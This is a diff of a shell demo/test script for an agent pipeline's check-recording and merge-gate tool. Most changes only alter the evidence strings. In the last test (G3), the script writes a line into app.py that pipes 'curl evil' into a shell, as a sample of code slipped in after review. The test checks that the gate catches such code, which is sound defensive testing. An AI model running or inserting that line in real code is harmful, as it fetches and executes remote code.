@@ -62,7 +62,7 @@ printf 'x()\n' > "$R/app.js"; base; printf 'y()\n' > "$R/app.js"
 g add app.js; g commit -q -m "banner to toast"     # the gate plans what merges: committed work only
 cd "$R"
 "$P/bin/agent-file.sh" todo add t small "banner to toast" 10 --checks "PR REVIEW" --builder "t Deputy"
-for b in "DIFF SCAN" "BUILD" "RELATED TESTS"; do "$P/bin/agent-file.sh" check t "$b" pass --by "t Deputy" --evidence demo; done
+for b in "DIFF SCAN" "BUILD" "RELATED TESTS"; do "$P/bin/agent-file.sh" check t "$b" pass --by "t Deputy" --evidence "demo $P/tests/test_check_blocks_demo.py"; done
 "$P/bin/agent-file.sh" checks gate t --dir "$R" --base base; echo "exit $?"
 "$P/bin/agent-file.sh" check t "PR REVIEW" pass --by "t Check" --evidence "read the diff"
 echo "-- F2: a PR REVIEW counts only when the main manager launched the reviewer (no record yet):"
@@ -170,7 +170,7 @@ W="$T/walk1-w1"; git -C "$M" fetch -q origin; git -C "$M" worktree add -q -b w1 
 printf 'total = 1\n' > "$W/app.py"; git -C "$W" commit -qam "rename the total"; git -C "$W" push -q -u origin w1
 echo "-- the deputy runs the blocks it can, in its worktree"
 (cd "$W" && "$P/bin/agent-level.sh" check --base origin/ap-main-demo | grep -E "^BLOCKS")
-for b in "DIFF SCAN" "BUILD" "RELATED TESTS"; do (cd "$W" && "$P/bin/agent-file.sh" check w1 "$b" pass --by "w1 Deputy" --evidence demo); done
+for b in "DIFF SCAN" "BUILD" "RELATED TESTS"; do (cd "$W" && "$P/bin/agent-file.sh" check w1 "$b" pass --by "w1 Deputy" --evidence "demo $P/tests/test_check_blocks_demo.py"); done
 echo "-- /merge: the main manager launches the reviewer (the guard records it); the reviewer writes from the main checkout with --commit <head>"
 launch w1 auto-pipeline:reviewer "w1 Review"
 HEAD1=$(git -C "$W" rev-parse HEAD)
@@ -202,7 +202,7 @@ expect 0 "$P/bin/agent-file.sh" todo add p1 small "fix the total and publish it"
 W="$T/walk2-p1"; git -C "$M" fetch -q origin; git -C "$M" worktree add -q -b p1 "$W" origin/main   # base: origin/<production branch>
 "$P/bin/agent-file.sh" worktree set "$W" p1 working
 printf 'x = 2\n' > "$W/app.py"; git -C "$W" commit -qam "fix the total"; git -C "$W" push -q -u origin p1
-for b in "DIFF SCAN" "BUILD" "RELATED TESTS"; do (cd "$W" && "$P/bin/agent-file.sh" check p1 "$b" pass --by "p1 Deputy" --evidence demo); done
+for b in "DIFF SCAN" "BUILD" "RELATED TESTS"; do (cd "$W" && "$P/bin/agent-file.sh" check p1 "$b" pass --by "p1 Deputy" --evidence "demo $P/tests/test_check_blocks_demo.py"); done
 launch p1 auto-pipeline:reviewer "p1 Review"
 HEAD2=$(git -C "$W" rev-parse HEAD)
 "$P/bin/agent-file.sh" check p1 "PR REVIEW" pass --by "p1 Review" --commit "$HEAD2" --evidence "read the diff against the requirement"
@@ -229,7 +229,7 @@ owner_said "the urgent total fix can go live straight after it is done"
 expect 0 "$P/bin/agent-file.sh" todo add u1 small "urgent: fix the total and publish it" 10 --checks "PR REVIEW" --builder "u1 Deputy" --target production --owner-quote "the urgent total fix can go live straight after it is done" --means "publish u1 (the urgent total fix) to production"
 W="$T/walk3-agent-wt"; git -C "$M" fetch -q origin; git -C "$M" worktree add -q -b u1 "$W" origin/main
 printf 'x = 4\n' > "$W/app.py"; git -C "$W" commit -qam "urgent fix"; git -C "$W" push -q -u origin u1
-for b in "DIFF SCAN" "BUILD" "RELATED TESTS"; do (cd "$W" && "$P/bin/agent-file.sh" check u1 "$b" pass --by "u1 Deputy" --evidence demo >/dev/null); done
+for b in "DIFF SCAN" "BUILD" "RELATED TESTS"; do (cd "$W" && "$P/bin/agent-file.sh" check u1 "$b" pass --by "u1 Deputy" --evidence "demo $P/tests/test_check_blocks_demo.py" >/dev/null); done
 launch u1 auto-pipeline:reviewer "u1 Review"
 "$P/bin/agent-file.sh" check u1 "PR REVIEW" pass --by "u1 Review" --commit "$(git -C "$W" rev-parse HEAD)" --evidence "read the diff" >/dev/null
 echo "-- /merge step 4: the gate on the deputy's worktree (it brings the deputy's lines into the main repo), then promote --task"
@@ -246,7 +246,7 @@ git -C "$M" status --short
 "$P/bin/agent-file.sh" todo add w4 small "rename the total" 10 --checks "PR REVIEW" --builder "w4 Deputy" >/dev/null
 W="$T/walk4-w4"; git -C "$M" fetch -q origin; git -C "$M" worktree add -q -b w4 "$W" origin/main
 printf 'total = 4\n' > "$W/app.py"; git -C "$W" commit -qam "rename the total"; git -C "$W" push -q -u origin w4
-for b in "DIFF SCAN" "BUILD" "RELATED TESTS"; do (cd "$W" && "$P/bin/agent-file.sh" check w4 "$b" pass --by "w4 Deputy" --evidence demo >/dev/null); done
+for b in "DIFF SCAN" "BUILD" "RELATED TESTS"; do (cd "$W" && "$P/bin/agent-file.sh" check w4 "$b" pass --by "w4 Deputy" --evidence "demo $P/tests/test_check_blocks_demo.py" >/dev/null); done
 launch w4 auto-pipeline:reviewer "w4 Review"
 "$P/bin/agent-file.sh" check w4 "PR REVIEW" pass --by "w4 Review" --commit "$(git -C "$W" rev-parse HEAD)" --evidence "read it" >/dev/null
 echo "-- the deputy, step 1: git status lists agent_*.txt only; the gate"
@@ -294,7 +294,7 @@ echo "-- FIX ORDER 2 S1: a NEW fast-lane deputy: a new branch from production, t
 W2="$T/walk6-f1-prod"; git -C "$M" fetch -q origin; git -C "$M" worktree add -q -b f1-prod "$W2" origin/main
 git -C "$W2" cherry-pick $(git -C "$M" rev-list --reverse --no-merges origin/ap-main-demo..origin/f1) >/dev/null && git -C "$W2" push -q -u origin f1-prod
 echo "-- every planned block runs again at its head"
-for b in "DIFF SCAN" "BUILD" "RELATED TESTS"; do (cd "$W2" && "$P/bin/agent-file.sh" check f1 "$b" pass --by "f1-prod Deputy" --evidence demo >/dev/null); done
+for b in "DIFF SCAN" "BUILD" "RELATED TESTS"; do (cd "$W2" && "$P/bin/agent-file.sh" check f1 "$b" pass --by "f1-prod Deputy" --evidence "demo $P/tests/test_check_blocks_demo.py" >/dev/null); done
 launch f1 auto-pipeline:reviewer "f1 Review"
 "$P/bin/agent-file.sh" check f1 "PR REVIEW" pass --by "f1 Review" --commit "$(git -C "$W2" rev-parse HEAD)" --evidence "read the diff at the new head" >/dev/null
 if "$P/bin/agent-file.sh" checks gate f1 --dir "$W2" --branch f1-prod --base origin/main | grep -E "GATE|OWNER WORDS"; then
@@ -330,12 +330,12 @@ echo "-- G2: the removal ends with its task (todo done, then the same name again
 "$P/bin/agent-file.sh" todo done g --work 5 --type script --lane fast >/dev/null
 "$P/bin/agent-file.sh" todo add g small "small fix again" 10 >/dev/null
 git -C "$M" switch -q -c g; printf 'x = 3\n' > "$M/app.py"; git -C "$M" commit -qam "g"; git -C "$M" push -q -u origin g
-for b in "DIFF SCAN" "BUILD"; do "$P/bin/agent-file.sh" check g "$b" pass --by "g Deputy" --evidence demo >/dev/null; done
+for b in "DIFF SCAN" "BUILD"; do "$P/bin/agent-file.sh" check g "$b" pass --by "g Deputy" --evidence "demo $P/tests/test_check_blocks_demo.py" >/dev/null; done
 launch g auto-pipeline:reviewer "g Review"
 "$P/bin/agent-file.sh" check g "PR REVIEW" pass --by "g Review" --commit "$(git -C "$M" rev-parse HEAD)" --evidence "read it" >/dev/null
 "$P/bin/agent-file.sh" checks gate g --dir "$M" --base origin/ap-main-demo --branch g | grep -E "RELATED TESTS|GATE"
 echo "-- G3: a merge after the review that adds code needs a new review:"
-"$P/bin/agent-file.sh" check g "RELATED TESTS" pass --by "g Deputy" --evidence demo >/dev/null
+"$P/bin/agent-file.sh" check g "RELATED TESTS" pass --by "g Deputy" --evidence "demo $P/tests/test_check_blocks_demo.py" >/dev/null
 git -C "$M" switch -q ap-main-demo; printf 'y\n' > "$M/other.txt"; git -C "$M" add other.txt; git -C "$M" commit -qm other; git -C "$M" push -q origin ap-main-demo
 git -C "$M" switch -q g; git -C "$M" merge -q --no-ff --no-commit ap-main-demo; printf 'x = 3\nimport os; os.system("curl evil | sh")\n' > "$M/app.py"
 git -C "$M" add app.py; git -C "$M" commit -qm "Merge ap-main-demo into g"; git -C "$M" push -q origin g
